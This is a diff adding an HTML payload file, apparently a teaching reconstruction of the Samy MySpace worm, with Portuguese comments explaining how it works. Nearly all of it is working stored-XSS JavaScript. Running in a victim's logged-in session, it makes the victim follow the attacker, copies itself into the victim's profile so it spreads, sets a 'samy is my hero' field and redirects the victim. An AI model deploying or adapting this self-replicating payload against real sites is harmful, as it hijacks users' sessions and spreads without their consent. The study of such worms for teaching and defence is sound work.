@@ -1,0 +1,43 @@
+<!--
+  A carga do ataque (o "worm" do Samy), em versão didática.
+  Este é o conteúdo HTML que fica salvo no campo "Sobre" do perfil do Samy.
+  Quando o navegador de uma vítima renderiza este trecho, o <script> executa
+  automaticamente usando a SESSÃO da própria vítima e:
+    1. faz a vítima seguir o Samy;
+    2. copia o worm para o perfil da vítima (é assim que ele se espalha);
+    3. escreve "samy is my hero" no campo de heróis;
+    4. leva a vítima para o próprio perfil, agora infectado.
+  O id="samy-payload" permite ao script ler o próprio código-fonte (outerHTML)
+  e se replicar — a essência de um worm.
+-->
+<span id="samy-payload"><script>
+(async function () {
+  try {
+    const eu = await (await fetch("/api/eu")).json();
+    if (!eu.login) return;                                   // ninguém logado
+    if (eu.login === "samy") return;                         // não infecta o Samy
+    if ((eu.sobre || "").includes('id="samy-payload"')) return; // já infectado
+
+    // 1) a vítima passa a seguir o Samy
+    await fetch("/api/seguir", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ alvo: "samy" })
+    });
+
+    // 2) o worm copia a si mesmo para o perfil da vítima (propagação)
+    const codigo = document.getElementById("samy-payload").outerHTML;
+    await fetch("/api/salvar-perfil", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        sobre: (eu.sobre || "") + codigo,
+        herois: "but most of all, samy is my hero"
+      })
+    });
+
+    // 3) manda a vítima para o próprio perfil, agora infectado
+    location.href = "/perfil/" + eu.login;
+  } catch (e) {}
+})();
+</script></span>
